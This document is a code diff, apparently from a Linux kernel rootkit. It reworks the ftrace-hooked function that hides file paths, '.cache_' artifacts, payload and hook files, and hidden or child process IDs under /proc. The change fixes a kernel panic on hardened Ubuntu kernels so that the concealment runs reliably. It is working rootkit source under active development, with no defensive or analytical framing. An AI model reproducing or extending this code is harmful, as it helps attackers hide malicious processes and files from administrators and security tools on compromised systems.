@@ -9,33 +9,46 @@
 
 
 #define PATH_BUF_SIZE 256
-notrace bool should_hide_path(const char __user *pathname)
+/*
+ * HARDENED_USERCOPY on Ubuntu 5.4/5.15 panics in strncpy_from_user() when
+ * the destination is a stack buffer that the frame-based object-size check
+ * cannot validate (ftrace-hooked callers confuse the stack frame walker).
+ * Use __getname()/putname() which allocates from the names_cache slab —
+ * usercopy whitelists slab allocations unconditionally.
+ */
+notrace __attribute__((noinline))
+bool should_hide_path(const char __user *pathname)
 {
-    char buf[PATH_BUF_SIZE];
+    char *buf;
     long copied;
+    bool ret = false;
     int i, pid;
 
     if (!pathname)
         return false;
 
-    memset(buf, 0, PATH_BUF_SIZE);
-    copied = strncpy_from_user(buf, pathname, PATH_BUF_SIZE - 1);
-    if (copied < 0)
+    buf = __getname();
+    if (!buf)
         return false;
 
-    buf[PATH_BUF_SIZE - 1] = '\0';
+    copied = strncpy_from_user(buf, pathname, PATH_MAX - 1);
+    if (copied < 0) {
+        __putname(buf);
+        return false;
+    }
+    buf[PATH_MAX - 1] = '\0';
 
     /* v6.18: pattern-hidden initrd backup must stay stat-able, else
      * cp/mv/[ -f ] (incl. our own uninstall restore) fail with ENOENT
      * while open() still works. */
     if (strstr(buf, "/boot/initrd.img-") != NULL)
-        return false;
+        goto out;
     /* Same reason for our own payload/hook/unlock files: they carry the
      * pattern in their names but must stay stat-able for shell tooling. */
     if (strstr(buf, "/var/lib/.cache_") != NULL)
-        return false;
+        goto out;
     if (strstr(buf, "/etc/initramfs/") != NULL)
-        return false;
+        goto out;
 
     /* Basename starting with .cache_ catches rootkit artifacts not covered by
      * nch_patterns (.cache_ld in /dev/shm, .cache_sys/.cache_unlock/.cache_kmod
@@ -44,13 +57,17 @@ notrace bool should_hide_path(const char __user *pathname)
     {
         const char *bname = strrchr(buf, '/');
         if (bname && bname[1] == '.' &&
-            strncmp(bname + 2, "cache_", 6) == 0)
-            return true;
+            strncmp(bname + 2, "cache_", 6) == 0) {
+            ret = true;
+            goto out;
+        }
     }
 
     for (i = 0; nch_patterns[i] != NULL; i++) {
-        if (ci_contains(buf, nch_patterns[i]))
-            return true;
+        if (ci_contains(buf, nch_patterns[i])) {
+            ret = true;
+            goto out;
+        }
     }
 
     if (!strncmp(buf, "/proc/", 6)) {
@@ -67,16 +84,19 @@ notrace bool should_hide_path(const char __user *pathname)
         pid_buf[j] = '\0';
 
         if (kstrtoint(pid_buf, 10, &pid) < 0)
-            return false;
+            goto out;
 
         if (j > 0 && (is_hidden_pid(pid) || is_child_pid(pid) || pid_is_thread(pid))) {
             if (pid == (int)task_tgid_vnr(current))
-                return false;
-            return true;
+                goto out;
+            ret = true;
+            goto out;
         }
     }
 
-    return false;
+out:
+    __putname(buf);
+    return ret;
 }
 
 static notrace int count_hidden_subdirs(const char __user *pathname_user)
